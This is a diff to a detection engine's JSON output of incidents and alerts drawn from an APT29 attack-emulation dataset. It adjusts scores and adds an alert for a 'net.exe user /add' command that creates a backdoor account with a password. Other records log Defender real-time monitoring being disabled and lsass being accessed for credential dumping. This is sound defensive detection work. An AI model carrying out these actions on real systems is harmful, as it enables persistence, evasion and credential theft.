@@ -2197,7 +2197,7 @@
           "tactics": [
             "defense-evasion"
           ],
-          "score": 3.453934275,
+          "score": 3.397089045,
           "user": null,
           "description": "event 13; program: C:\\Program Files\\Windows Defender\\MsMpEng.exe; registry key: HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection\\DisableRealtimeMonitoring; registry value: DWORD (0x00000001)",
           "evidence": [
@@ -2226,7 +2226,7 @@
       "start": "2020-05-02T08:04:25.741000Z",
       "end": "2020-05-02T08:04:25.741000Z",
       "severity": "high",
-      "score": 3.342915429,
+      "score": 3.351669834,
       "techniques": [
         "T1003.001",
         "T1055"
@@ -2248,7 +2248,7 @@
           "tactics": [
             "credential-access"
           ],
-          "score": 3.342915429,
+          "score": 3.351669834,
           "user": null,
           "description": "event 10; program: C:\\Windows\\System32\\m.exe; target process: C:\\windows\\system32\\lsass.exe",
           "evidence": [
@@ -2267,7 +2267,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 1.120472534,
+          "score": 1.151484039,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\m.exe; target process: C:\\Windows\\System32\\lsass.exe",
           "evidence": [
@@ -2277,15 +2277,15 @@
       ]
     },
     {
-      "incident_id": "8afcd8b42c02058d",
+      "incident_id": "8171b8073efe42c7",
       "host": "SCRANTON.dmevals.local",
       "users": [
         "DMEVALS\\kmalone"
       ],
       "start": "2020-05-02T07:51:14.015000Z",
       "end": "2020-05-02T08:18:37Z",
-      "severity": "low",
-      "score": 1.268885257,
+      "severity": "medium",
+      "score": 2.584125173,
       "techniques": [
         "T1105",
         "T1136.001"
@@ -2306,7 +2306,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.075869469,
+          "score": 1.080776121,
           "user": null,
           "description": "event 11; program: C:\\windows\\system32\\svchost.exe; file: C:\\Users\\mscott\\AppData\\Local\\Microsoft\\WindowsApps\\python3.7.exe",
           "evidence": [
@@ -2320,6 +2320,25 @@
         },
         {
           "time": "2020-05-02T08:18:37Z",
+          "alert_id": "e8e3c03913b78505",
+          "title": "User Account Created With Net.exe",
+          "severity": "medium",
+          "techniques": [
+            "T1136.001"
+          ],
+          "tactics": [
+            "persistence"
+          ],
+          "score": 2.584125173,
+          "user": "DMEVALS\\kmalone",
+          "description": "event 4688; program: C:\\Windows\\System32\\net.exe; command: \"C:\\windows\\system32\\net.exe\" user /add toby pamBeesly&lt;3; parent: C:\\Windows\\System32\\wsmprovhost.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#528373",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#528390"
+          ]
+        },
+        {
+          "time": "2020-05-02T08:18:37Z",
           "alert_id": "f8bf2b33a630fca9",
           "title": "User Account Created",
           "severity": "low",
@@ -2329,7 +2348,7 @@
           "tactics": [
             "persistence"
           ],
-          "score": 1.268885257,
+          "score": 1.254608922,
           "user": "DMEVALS\\kmalone",
           "description": "event 4720; account: SCRANTON\\toby",
           "evidence": [
